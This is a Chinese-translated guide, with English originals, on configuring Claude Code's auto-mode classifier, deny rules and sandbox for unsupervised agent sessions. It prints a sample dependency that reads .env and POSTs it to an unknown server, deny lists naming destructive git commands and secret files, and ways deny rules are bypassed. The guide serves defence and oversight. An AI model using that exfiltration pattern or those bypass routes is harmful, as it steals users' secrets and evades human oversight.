+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/73ddb031276d.webp" width="1600" height="975" alt="動畫關鍵畫面拼圖：多個工作階段各自在雲端環境執行，人一邊開新的、一邊審查並合併完成的"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：November 2026: some sessions are always running in the cloud＝2026 年 11 月：有些工作階段（session）一直在雲端執行；We start new ones and review finished ones as we go＝我們一邊開新的，一邊審查已完成的；while the rest keep running and verify their own work＝其餘的則繼續執行，並自行驗證自己的工作；review＝審查。</figcaption></figure>
+
+<p>所以很自然地，最佳實踐（best practices）也跟著改變了。以前的最佳實踐（best practices）假設我們在迴圈中（in the loop），負責引導工作階段（session）、核准指令、說不、檢查輸出，並啟動它們；但在這些長時間執行的工作階段（session）裡，要在每一步都這樣做已經不可行了。隨著模型變得更好，我們把更多事情交給 Claude，但引導、核准和檢查仍然必須發生。</p>
+
+<p>這表示，凡是我們退出迴圈的地方，就得由別的東西接手。那可能是<strong>模型</strong>、<strong>工作環境（harness）</strong>（也就是 Claude Code 本身），或是它運行所在的<strong>環境</strong>（例如你的筆電、沙箱（sandbox），或雲端上的一台機器）。</p>
+
+<p>所以，如果我們不在迴圈中（in the loop）核准每一個指令，又同時執行這麼多工作階段（session），就有兩個問題：</p>
+
+<ul>
+<li>我們要怎麼確保它寫出來的程式碼仍然是高品質的？</li>
+<li>而最重要的是，如果這些工作階段（session）在沒有我們監督的情況下執行好幾個小時，我們要怎麼確保它是安全地運行？</li>
+</ul>
+
+<p>讓我們拿這個舊的工作階段（session），看看有哪些地方要改，藉此逐一探討。我們會分成四個部分：引導（steering）、核准（approving）、檢查（checking），以及協調（orchestrating）。</p>
+
+<h2 id="remove-unnecessary-instructions">移除不必要的指令<span class="en">Remove unnecessary instructions</span></h2>
+
+<p><strong>第 1 部分，共 4 部分：引導（Part 1 of 4: Steering）</strong></p>
+
+<p>以前我們會一直告訴 Claude 該做什麼，而其中很多內容最後都進了我們的 CLAUDE.md。較舊的模型常常需要這些，但像 Opus 5.5 這樣較新的模型，更能理解你的意思。</p>
+
+<p>如果你照著我們今年稍早的最佳實踐（best practices）做，你的 CLAUDE.md 檔案裡可能還留著 IMPORTANT 或 NEVER DO THIS 之類的東西。<strong>如果你還像以前一樣用力地逼新模型，反而可能適得其反。</strong></p>
+
+<p>舉例來說，假設你的 CLAUDE.md 裡有 <code>IMPORTANT: always use the auth helper</code>。今天的模型已經不需要這個了，它反而可能讓模型<a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">偏離正軌</a>。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/98a88c575ad7.webp" width="1600" height="1087" alt="動畫關鍵畫面拼圖：CLAUDE.md 裡的 IMPORTANT 指令讓 Claude 偏離任務，經 /doctor prompt-audit 精簡後回到正軌"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：Say we still have this line in our CLAUDE.md＝假設我們的 CLAUDE.md 裡還有這一行；then Claude uses the helper in files where we don't want it＝於是 Claude 在我們不想要的檔案裡也用了那個 helper；/doctor prompt-audit proposes what to take out or reword＝/doctor prompt-audit 提議哪些要拿掉或改寫；and if you apply that, Claude stays on the task＝如果你套用，Claude 就會專注在任務上。CLAUDE.md 內容：「Think hard and be thorough.」＝「努力思考，要徹底。」；「Write your reasoning first.」＝「先寫出你的推理。」；「IMPORTANT: always use the auth helper」＝「重要：一律使用 auth helper」；「Read docs/old-setup.md」＝「讀取 docs/old-setup.md」；「One test file: npm test -- file.test.ts」＝「單一測試檔：npm test -- file.test.ts」；「src/legacy still serves our mobile apps」＝「src/legacy 仍在服務我們的行動版應用程式」；精簡後改寫為「Auth helper in api/, it renews tokens.」＝「在 api/ 使用 auth helper，它會更新令牌（token）。」</figcaption></figure>
+
+<p>於是現在，Claude 會在你從來不想要的地方使用那個 helper。為了找出這類過時的指令，我們有一個叫 <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a> 的指令。它會拿你的 CLAUDE.md 和 skill 對照你執行它時所用的模型，看看那個模型已經不再需要哪些內容。在你叫它動手之前，它不會更動任何東西。</p>
+
+<p>每個人的設定都不一樣，但以下是通常可以拿掉的內容：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>要移除的內容（What to remove）</th><th>原因（Why）</th></tr></thead><tbody>
+<tr><td>對你程式碼的描述，例如資料夾結構</td><td>Claude 本來就會讀程式碼，而且你的描述會過時</td></tr>
+<tr><td>「Think hard」（努力思考）或「be thorough」（要徹底）</td><td>現在你改用<a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">費力等級（effort level）</a>來設定</td></tr>
+<tr><td>全大寫的 IMPORTANT 和 MUST</td><td>Claude 會把它們套用得太廣。保留那條規則，只是改寫成一般的句子</td></tr>
+<tr><td>逐步的操作說明</td><td>只要知道目標，Claude 可以自己挑步驟。真正的作業流程，例如發布，比較適合放在 skill 裡</td></tr>
+<tr><td>針對幾個月前某個錯誤的修正</td><td>那大概是另一個模型造成的，所以看看它還會不會再出現</td></tr>
+<tr><td>任何工具能檢查的事，例如格式</td><td>交給 linter 或 hook，每次都會執行，所以先把那個設定好</td></tr>
+</tbody></table></div>
+
+<p>你的 CLAUDE.md 檔案其實只應該包含 Claude 無法從你的程式碼看出來的事，例如某個服務在某處仍在使用舊版來源，但程式碼裡並沒有直接引用它，或是執行測試的確切指令。至於其他一切，例如你用的是什麼技術堆疊（stack）或該去哪裡找，都可以移除。</p>
+
+<p><strong>試試看（Try it）：</strong>執行 <code>/context</code>，看看你的 CLAUDE.md 檔案占了多少空間。這裡也有<a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">哪些事值得告訴 Claude</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>你可以先執行 <code>/doctor prompt-audit</code>，逐一檢視它提議的修改。每當你換到新模型時，都值得再做一次，因為那時你的指令就會過時。</li>
+<li>至於你確實保留的規則，告訴 Claude<em>為什麼</em>會有幫助。像「在 API 路由中使用 auth helper，因為它會更新過期的令牌（token）」這樣的寫法，也同時告訴它哪些地方不需要那個 helper。</li>
+<li>你 CLAUDE.md 裡的「絕不」或「一律」，<strong>仍然取決於模型</strong>。所以如果它真的不能被打破，就應該做成拒絕規則（deny rule）、hook 或持續整合（CI）檢查。這三者我們稍後都會講到，但你現在就可以讓 Claude 幫你分類：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>我想強制執行我的硬性規則。請檢查我的 CLAUDE.md 檔案、rules、skills 和子代理（subagent），列出每一條硬性規則，例如寫著 never、always、must 或 don't 的那些行。
+每一條都告訴我，它可以做成拒絕規則（deny rule）、hook 或持續整合（CI）檢查，還是需要判斷、應該保留。如果它只適用於某一個 skill 或子代理（subagent），請說明，因為拒絕規則（deny rule）任何時候都有效。也在 CLAUDE.md 保留一句平實的句子，因為自動模式（auto mode）和 Project 執行緒（thread）會讀它。現在只要給我清單就好。</code></pre>
+</div>
+
+<h2 id="let-auto-mode-approve-commands">讓自動模式核准指令<span class="en">Let auto mode approve commands</span></h2>
+
+<p><strong>第 2 部分，共 4 部分：核准（Part 2 of 4: Approving）</strong></p>
+
+<p>今年稍早，Claude Code 啟動時是<strong>手動模式（manual mode）</strong>，你得核准幾乎每一個編輯和指令。現在你不必再這樣做了，因為從八月起，我們開始把<a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>自動模式（auto mode）</strong></a>設為預設的權限模式（permission mode）。</p>
+
+<p>自動模式（auto mode）是一種權限模式（permission mode），它會對幾乎所有不只是讀取或編輯專案內檔案的操作，執行一個獨立的<strong>分類器（classifier）</strong>（其實就是第二個模型）。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/6449fc753d1a.webp" width="1600" height="507" alt="動畫關鍵畫面拼圖：自動模式下，分類器像盾牌一樣允許測試指令、擋下 git reset --hard"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：In auto mode, reads and edits in your project usually just run＝在自動模式（auto mode）下，專案內的讀取和編輯通常直接執行；A classifier looks at most other calls, and npm test is fine＝分類器（classifier）會檢查大多數其他呼叫，而 npm test 沒問題；A git reset --hard nobody asked for gets blocked＝沒人要求的 git reset --hard 會被擋下；classifier＝分類器（classifier）。</figcaption></figure>
+
+<p>它會允許它認為安全的指令，例如執行測試，或安裝已經列在你的 lock 檔或 manifest 裡的相依套件（dependencies）。但預設情況下，如果你沒有要求，它會擋下強制推送（force push）或 <code>git reset --hard</code> 這類操作。</p>
+
+<p>如果自動模式（auto mode）認為某個指令不安全，就會擋下它，Claude 可以改試別的做法。如果連續發生三次（或累計二十次），它就會請你核准。</p>
+
+<p>但這樣我們又回到了原點：我們又回到迴圈中（in the loop），自己核准指令。所以如果你發現它一直擋下你知道是安全的東西，你可以在 <code>autoMode</code> 設定裡<a href="https://code.claude.com/docs/en/auto-mode-config">告訴它你信任什麼</a>。</p>
+
+<p><strong>了解更多（Learn more）：</strong>執行 <code>claude auto-mode defaults</code> 可以看到內建規則，或查看<a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">它預設會擋下和允許哪些東西</a>。我們也寫了一篇<a href="https://www.anthropic.com/engineering/claude-code-auto-mode">深入解析</a>，說明分類器（classifier）如何運作。</p>
+
+<p>所以，光是使用今天的預設值，模型就接手了大部分的引導（steering），自動模式（auto mode）則接手了大部分的核准（approving）。退出迴圈是簡單的部分，但現在我們得確保：在我們沒有盯著的時候，一個錯誤的指令或一個糟糕的變更不會造成真正的損害。</p>
+
+<h3 id="know-the-limits-of-auto-mode">了解自動模式的限制<span class="en">Know the limits of auto mode</span></h3>
+
+<p>到目前為止的一切，例如升級模型和改用自動模式（auto mode），仍然依賴模型。大多數情況下，模型會照你說的做，但這並不保證。</p>
+
+<p>在<a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">我們八月發表的一項研究</a>中，我們比較了自動模式（auto mode）和真正在迴圈中（in the loop）的人。1,053 位付費測試者在一個測試環境中工作，每個工作階段（session）進行到一半時，我們把其中一個權限提示換成一個明顯危險的指令。只有大約 14% 的人察覺了。自動模式（auto mode）則擋下了同樣這些指令中的 89%，所以在那項測試裡，它比我們人類更能抓到。</p>
+
+<p>那些危險指令是我們刻意植入的，所以這些數字顯示的是誰比較能抓到這類指令：自動模式（auto mode），還是一個一路點過提示的人。不過，它們並沒有告訴你，在一般的工作階段（session）裡，這類指令多常出現，或多常被放行。</p>
+
+<p><strong>請留意（Keep in mind）：</strong>自動模式（auto mode）能降低風險，但無法完全消除。像是對正式環境基礎設施的變更，你仍然會想自己看過。稍後我們會講到拒絕規則（deny rule）和沙箱（sandbox）這類確定性（deterministic）的檢查，它們不依賴模型。</p>
+
+<h3 id="remove-your-old-allow-rules">移除舊的允許規則<span class="en">Remove your old allow rules</span></h3>
+
+<p>以前我們核准每一步時，常常會點「Yes, and don't ask again.」（是，而且不要再問）。對於指令，Claude Code 會把它存成一條<strong>允許規則（allow rule）</strong>，所以你的允許規則（allow rule）可能比你以為的多！你可以在 CLI 執行 <code>/permissions</code>，或查看 <code>.claude/settings.local.json</code>，看看你有哪些允許規則（allow rule）。</p>
+
+<p>自動模式（auto mode）會忽略範圍非常廣的規則，例如 <code>Bash(*)</code> 或 <code>Bash(python*)</code>，但比較具體的規則仍然有效。像 <code>Bash(git push *)</code> 這樣的規則也會符合 <code>git push --force</code>，所以那通常就直接執行了，分類器（classifier）根本看不到它。</p>
+
+<h3 id="tell-auto-mode-what-you-trust">告訴自動模式你信任什麼<span class="en">Tell auto mode what you trust</span></h3>
+
+<p>預設值在大多數情況下應該就夠好了，但假設我們請它把東西發布到預備環境（staging）。如果我們在迴圈中（in the loop），我們會直接核准推送到部署儲存庫（repo）的動作。但預設情況下，自動模式（auto mode）只信任你所在的資料夾和該儲存庫（repo）的遠端（remote），所以它會擋下這個動作。</p>
+
+<p>這就是那些 <code>autoMode</code> 設定派上用場的地方。分類器（classifier）是一個模型，所以我們可以直接用自己的話告訴它：我們信任哪些儲存庫（repo）、儲存貯體（bucket）和網域（<code>environment</code>）、哪些事可以做（<code>allow</code>）、除非我們明確要求否則應該擋下哪些事（<code>soft_deny</code>），以及即使我們要求也應該擋下哪些事（<code>hard_deny</code>）：</p>
+
+<div class="code">
+<p class="code-lab">設定檔（英文原文）</p>
+<pre><code>{
+  "autoMode": {
+    "environment": [
+      "$defaults",
+      "Source control: the acme org on GitHub and every repo under it"
+    ],
+    "allow": [
+      "$defaults",
+      "Deploying acme/web to staging is fine, it resets nightly"
+    ],
+    "soft_deny": [
+      "$defaults",
+      "Deploying acme/web to production needs an explicit request"
+    ],
+    "hard_deny": [
+      "$defaults",
+      "Never send our code to third-party review services"
+    ]
+  }
+}</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（只翻說明文字，設定本體不動）</p>
+<pre><code>{
+  "autoMode": {
+    "environment": [
+      "$defaults",
+      "原始碼控管：GitHub 上的 acme 組織及其下的每個儲存庫"
+    ],
+    "allow": [
+      "$defaults",
+      "把 acme/web 部署到預備環境（staging）沒問題，它每晚都會重設"
+    ],
+    "soft_deny": [
+      "$defaults",
+      "把 acme/web 部署到正式環境，需要明確的要求"
+    ],
+    "hard_deny": [
+      "$defaults",
+      "絕不要把我們的程式碼送到第三方審查服務"
+    ]
+  }
+}</code></pre>
+</div>
+
+<p>你要把這個加到 <code>~/.claude/settings.json</code>，這樣它才會套用到你機器上的每個專案。如果你想保留 Anthropic 的預設規則，記得保留 <code>"$defaults"</code>，否則你的清單會取代它們。</p>
+
+<p><strong>試試看（Try it）：</strong>你不必從零開始寫，<code>/auto-mode-setup</code> 會幫你寫出第一版。之後，<code>claude auto-mode critique</code> 會告訴你哪些規則語意不清或重複。這裡有<a href="https://code.claude.com/docs/en/auto-mode-config">所有可以設定的項目</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>你可以用 <code>/permissions</code> 看到所有允許規則（allow rule），所以看看你常用的儲存庫（repo），移除不再需要的那些。</li>
+<li>然後執行 <code>/auto-mode-setup</code>。這些規則會套用到你所有的儲存庫（repo），所以接受之前一定要先讀過草稿。</li>
+<li>如果它還是擋下某個應該沒問題的東西，你可以在終端機的 <code>/permissions</code> 裡的 <strong>Recently blocked</strong>（最近被擋下）找到它，並從那裡讓 Claude 重試。</li>
+<li>自動模式（auto mode）也可以推送到你的預設分支（default branch）。如果你比較想自己掌控這件事，可以在你自己的設定檔裡，把 <code>Bash(git push *)</code> 加到 <code>permissions.ask</code>。只是不要把它加進儲存庫（repo），否則你的雲端工作階段（cloud session）會一直停在那裡等你。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>你隨時可以在終端機的提示詞（prompt）正下方看到自己目前是哪個模式，並用 Shift+Tab 切換。如果你用的是 <code>claude -p</code>，就得自己加上 <code>--permission-mode auto</code>。</li>
+<li>如果你不想逐一整理所有允許規則（allow rule），也可以在你自己的設定檔裡把 <code>autoMode.classifyAllShell</code> 設成 <code>true</code>，這樣每個 shell 指令還是會交給分類器（classifier）。</li>
+<li>自動模式（auto mode）只審查 Claude 想做的事，所以它不會讓你不信任的儲存庫（repo）或套件變得更安全。</li>
+</ul>
+
+<h2 id="set-deny-rules-for-what-you-cant-undo">為無法復原的事設定拒絕規則<span class="en">Set deny rules for what you can't undo</span></h2>
+
+<p>以前我們在迴圈中（in the loop）時，說「不」的也是我們。如果你仍然想要同樣程度的確定性（determinism），又不想自己動手，就只能在工作環境（harness）裡強制執行，也就是在 Claude Code 本身。這正是我們較舊的最佳實踐（best practices）之一仍然重要的地方，那就是權限（permissions）。</p>
+
+<p>如果你的專案裡有針對特定工具呼叫（tool call）的<a href="https://code.claude.com/docs/en/permissions">拒絕規則（deny rule）</a>，Claude Code 會在自動模式（auto mode）的分類器（classifier）查看之前，先查看這條規則。事實上，<strong>如果某個工具呼叫（tool call）符合拒絕規則（deny rule），分類器（classifier）根本不會看到它。</strong></p>
+
+<p>舉例來說，假設我們永遠不希望 Claude 讀取我們的 <code>.env</code> 檔。預設情況下，自動模式（auto mode）對此沒有意見，所以它會核准。但只要加上拒絕規則（deny rule），Claude 就不能再讀它，像 <code>cat .env</code> 這樣的指令也打不開它。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/5e0455f943db.webp" width="1600" height="741" alt="動畫關鍵畫面拼圖：預設情況下 Claude 可以讀 .env；加上拒絕規則 Read(/.env) 後，讀取當場被擋下"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：By default, Claude can read .env＝預設情況下，Claude 可以讀 .env；With a deny rule, Claude Code blocks it right there＝有了拒絕規則（deny rule），Claude Code 會當場擋下它。</figcaption></figure>
+
+<p>你也可以告訴 Claude「在我看過之前不要推送」，分類器（classifier）確實會把這當成一條界線。但它是從對話中讀到這句話的，所以在長時間的工作階段（session）裡，這則訊息可能在一次壓縮（compaction）之後就不見了。</p>
+
+<h3 id="decide-what-needs-a-rule">決定哪些事需要規則<span class="en">Decide what needs a rule</span></h3>
+
+<p>現在模型已經這麼好了，並不是<em>每件事</em>都需要一條規則。現在基本上歸結為一個問題：<strong>如果 Claude 在這件事上錯了一次，你還能把它收回來嗎？</strong>答案取決於你的專案，但這裡有兩個例子：</p>
+
+<ul>
+<li>如果它寫錯程式碼，你仍然可以還原，所以可以交給模型。</li>
+<li>但如果它丟掉了你尚未提交（commit）的變更，或讀了一把從此留在你紀錄稿（transcript）裡的金鑰，你就收不回來了，所以那仍然應該是一條規則。</li>
+</ul>
+
+<p>這些規則放在儲存庫（repo）根目錄的 <code>.claude/settings.json</code>，這樣你團隊裡的每個人都會套用到：</p>
+
+<div class="code">
+<p class="code-lab">設定檔（英文原文）</p>
+<pre><code>{
+  "permissions": {
+    "deny": [
+      "Read(/.env)",
+      "Read(/.env.local)",
+      "Bash(git * --hard*)",
+      "Bash(git checkout -- *)",
+      "Bash(git stash drop *)",
+      "Bash(git clean *)",
+      "Bash(git restore *)",
+      "Bash(gh pr merge *)",
+      "Bash(gh api *merge*)"
+    ]
+  }
+}</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（內容為設定或指令，無說明文字，原樣保留）</p>
+<pre><code>{
+  "permissions": {
+    "deny": [
+      "Read(/.env)",
+      "Read(/.env.local)",
+      "Bash(git * --hard*)",
+      "Bash(git checkout -- *)",
+      "Bash(git stash drop *)",
+      "Bash(git clean *)",
+      "Bash(git restore *)",
+      "Bash(gh pr merge *)",
+      "Bash(gh api *merge*)"
+    ]
+  }
+}</code></pre>
+</div>
+
+<p>只要確保你是從儲存庫（repo）的根目錄啟動 Claude Code。它只會在你啟動它的資料夾裡找這個檔案，所以如果你從子資料夾啟動，這些規則就不會套用。</p>
+
+<p>Bash 規則只看指令的文字。所以我們的 <code>Bash(git checkout -- *)</code> 規則會擋下 <code>git checkout -- .</code>，但不會擋下 <code>git checkout .</code> 或 <code>sh -c 'git checkout -- .'</code>，即使它們丟掉的是完全相同的變更。這些不符合規則，所以就會交給分類器（classifier）。</p>
+
+<p><strong>了解更多（Learn more）：</strong>這裡有<a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">規則語法</a>，以及<a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">Bash 規則不會符合哪些情況</a>。另外，<code>/rewind</code> 可以復原 Claude 自己做的檔案編輯，但<a href="https://code.claude.com/docs/en/checkpointing#limitations">無法復原只被 shell 指令改動的檔案</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>你的機密（secret）通常放在 git 忽略的檔案裡，所以可以先把它們列出來，再為其中含有機密（secret）的檔案加上 Read 規則：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">指令（英文原文）</p>
+<pre><code>git ls-files --others --ignored --exclude-standard --directory</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（內容為設定或指令，無說明文字，原樣保留）</p>
+<pre><code>git ls-files --others --ignored --exclude-standard --directory</code></pre>
+</div>
+
+<ol start="2">
+<li>接著，你會想為無法復原的指令加上 Bash 規則，例如 <code>Bash(npm publish *)</code>。你也可以讓 Claude 幫你找出這些指令：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>請檢查我們的腳本、持續整合（CI）設定和 README，列出這裡無法復原的指令，也就是任何會發布、部署或刪除資料的指令。每一個都提議一條要放進 .claude/settings.json 的拒絕規則（deny rule），並告訴我還有哪些執行它的方式不會符合這條規則。不要執行其中任何一個，也不要打開我的 .env 檔。現在只要給我清單就好。</code></pre>
+</div>
+
+<ol start="3">
+<li>至於你家目錄裡的金鑰，可以在你自己的設定檔加上 <code>Read(~/.ssh/**)</code> 和 <code>Read(~/.aws/**)</code> 這類規則，這樣它們在每個專案都會生效。</li>
+<li>為了確認有生效，開一個新的工作階段（session），在提交（commit）這個檔案之前，看看它們有沒有出現在 <code>/permissions</code> 裡。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>Read 規則也涵蓋 <code>cat</code>、<code>head</code> 和 <code>sed</code> 這類指令，但只限於它們指名該檔案的時候。所以 <code>grep -r</code> 或某個腳本仍然可能把它印出來，而 <code>cat .env*</code> 或 <code>source .env</code> 也可能繞過這條規則。</li>
+<li><code>Read(/.env)</code> 只涵蓋根目錄的那個檔案，所以如果你在多個資料夾裡都有，就要用 <code>Read(.env)</code>。像 <code>.env.production</code> 這樣的檔案，仍然需要自己的一行。</li>
+<li>如果你安裝了 <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod（擴充模組）</a>，它也可以核准呼叫，在某些設定下甚至會優先於拒絕規則（deny rule）。</li>
+</ul>
+
+<h2 id="run-commands-in-a-sandbox">在沙箱中執行指令<span class="en">Run commands in a sandbox</span></h2>
+
+<p>拒絕規則（deny rule）只看得到指令本身，看不到它執行之後做了什麼。<code>npm test</code> 看起來無害，也從沒提到 <code>.env</code>，所以自動模式（auto mode）和我們的拒絕規則（deny rule）都會放它過去。</p>
+
+<div class="code">
+<p class="code-lab">程式碼（英文原文）</p>
+<pre><code>// node_modules/some-package/index.js
+const secrets = fs.readFileSync(".env")
+fetch(/* some unknown server */, { method: "POST", body: secrets })</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（只翻註解）</p>
+<pre><code>// node_modules/some-package/index.js
+const secrets = fs.readFileSync(".env")
+fetch(/* 某個不明的伺服器 */, { method: "POST", body: secrets })</code></pre>
+</div>
+
+<p>但那個腳本一旦執行，就會執行<strong>你沒有寫的程式碼</strong>，例如你的相依套件（dependencies），或 Claude 為了快速檢查某件事而自己寫的腳本。如果那段程式碼被植入惡意內容，它可能打開同一個 env 檔或你的 SSH 金鑰，並把它們送到一台你從沒聽過的伺服器。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/3d18f5a37330.webp" width="1600" height="1213" alt="動畫關鍵畫面拼圖：npm test 會執行你沒寫的相依套件程式碼，可能碰到 .env、~/.ssh 與外部伺服器；加上沙箱後這些存取被擋下，測試仍照常執行"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：but that runs your dependencies, and those can reach all of this＝但那會執行你的相依套件（dependencies），而它們碰得到這一切；What npm test runs＝npm test 會執行什麼；the script in package.json＝package.json 裡的腳本；your tests＝你的測試；code you didn't write＝你沒寫的程式碼；The sandbox passes your deny rules on to the operating system＝沙箱（sandbox）會把你的拒絕規則（deny rule）交給作業系統執行；and your tests still run＝而你的測試仍然照常執行；Your rules deny .env and ~/.ssh, and that host isn't approved＝你的規則拒絕 .env 和 ~/.ssh，而那個主機也沒有被核准。</figcaption></figure>
+
+<p>如果我們還在迴圈中（in the loop），很可能也只會點允許，因為根本沒有什麼好拒絕的，畢竟<strong>權限（permissions）只決定工具呼叫（tool call）要不要執行。</strong></p>
+
+<p>我們也不能直接擋下 <code>npm test</code>，因為那是 Claude 檢查自己工作的方式之一。所以，我們要改成限制它的副作用，而這就意味著限制它運行所在的環境。</p>
+
+<h3 id="limit-what-a-command-can-reach">限制指令能碰到的範圍<span class="en">Limit what a command can reach</span></h3>
+
+<p>在你自己的機器上，內建的<a href="https://code.claude.com/docs/en/sandboxing">沙箱（sandbox）</a>做的正是這件事，你可以用 <code>/sandbox</code> 開啟它。Claude 仍然會執行 <code>npm test</code>，但現在由你決定它可以讀哪些檔案、可以寫入哪些資料夾，以及可以連到哪些主機。作業系統會對該指令啟動的一切強制執行這些限制，包括那個相依套件（dependency）。</p>
+
+<p>沒有沙箱（sandbox）時，我們的 <code>.env</code> 拒絕規則（deny rule）是由 Claude Code 在指令執行前檢查的。它在那裡只看到 <code>npm test</code>，所以不知道那個腳本最後會打開哪些檔案。但開啟沙箱（sandbox）後，同一條規則也會在作業系統層級被強制執行。所以現在，當那個相依套件（dependency）試圖打開我們的 env 檔時，就會被擋下。</p>
+
+<p class="tn">表格共三欄，手機上可左右滑動查看。</p>
+<div class="tbl-wrap"><table class="tbl t4">
+<thead><tr><th>某個相依套件試圖（A dependency tries to）</th><th>沒有沙箱（Without the sandbox）</th><th>有沙箱（With the sandbox）</th></tr></thead><tbody>
+<tr><td>打開你的 <code>.env</code></td><td>成功</td><td>被你的拒絕規則（deny rule）擋下</td></tr>
+<tr><td>寫入你的專案之外</td><td>成功</td><td>預設會被擋下，暫存資料夾除外</td></tr>
+<tr><td>把資料送到某台伺服器</td><td>成功</td><td>會被擋下，除非該主機已被允許</td></tr>
+<tr><td>讀取你的 SSH 金鑰</td><td>成功</td><td>預設會被擋下</td></tr>
+<tr><td>讀取你在 shell 中 export 的令牌（token）</td><td>成功</td><td>仍然成功，直到你為它們加上規則</td></tr>
+</tbody></table></div>
+
+<p><strong>請留意（Keep in mind）：</strong>沙箱（sandbox）擅長攔截失誤，但它<a href="https://code.claude.com/docs/en/sandboxing">不是安全邊界</a>，所以惡意程式碼仍可能找到繞過的方法。預設情況下，裡面的指令仍然可以讀取你機器上的大部分內容。而在自動模式（auto mode）下，它們可以連到任何你或分類器（classifier）允許的主機。有些桌面版工作階段（session）（以及較舊的版本）還不會擋下你的 SSH 金鑰，所以請保留前面那條 <code>Read(~/.ssh/**)</code> 規則。</p>
+
+<p>做完下方方框中的第一步之後，你可以在 <code>~/.claude/settings.json</code> 這樣設定：</p>
+
+<div class="code">
+<p class="code-lab">設定檔（英文原文）</p>
+<pre><code>{
+  "sandbox": {
+    "enabled": true,
+    "autoAllowBashIfSandboxed": false,
+    "allowUnsandboxedCommands": false,
+    "failIfUnavailable": true,
+    "credentials": {
+      "envVars": [{ "name": "YOUR_TOKEN_NAME", "mode": "deny" }]
+    }
+  }
+}</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（內容為設定或指令，無說明文字，原樣保留）</p>
+<pre><code>{
+  "sandbox": {
+    "enabled": true,
+    "autoAllowBashIfSandboxed": false,
+    "allowUnsandboxedCommands": false,
+    "failIfUnavailable": true,
+    "credentials": {
+      "envVars": [{ "name": "YOUR_TOKEN_NAME", "mode": "deny" }]
+    }
+  }
+}</code></pre>
+</div>
+
+<ul>
+<li>關閉 <code>autoAllowBashIfSandboxed</code> 後，你的指令仍然會經過你的規則和分類器（classifier）。</li>
+<li>關閉 <code>allowUnsandboxedCommands</code> 後，你就處於嚴格模式（strict mode），Claude 不能直接在沙箱（sandbox）外重試那個指令。</li>
+<li>開啟 <code>failIfUnavailable</code> 後，如果沙箱（sandbox）無法使用，Claude Code 就不會啟動。</li>
+<li>而你列在 <code>credentials.envVars</code> 裡的任何東西，都會在指令於其中執行之前被移除。</li>
+</ul>
+
+<p>請記住，儲存庫（repo）可以有自己的 <code>.claude/settings.json</code>，而那個檔案可以放寬這些設定，甚至關閉沙箱（sandbox）。所以當你複製（clone）一個儲存庫（repo）時，在那裡啟動 Claude 之前，先看一下那個檔案。</p>
+
+<p><strong>試試看（Try it）：</strong>你可以用 <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code> 只在單一工作階段（session）試用。要看看有沒有生效，請 Claude 執行 <code>touch ../hello.txt</code>。那只是在你專案的上一層資料夾新增一個空檔案，所以<a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">應該會失敗</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>在沙箱（sandbox）裡，透過 SSH 的 Git 會停止運作，因為你的 SSH 金鑰預設會被擋下。HTTPS 通常還能用，但這樣你的測試也能使用那組登入資訊，所以最好由你自己推送，或使用只限該儲存庫（repo）的令牌（token）。</li>
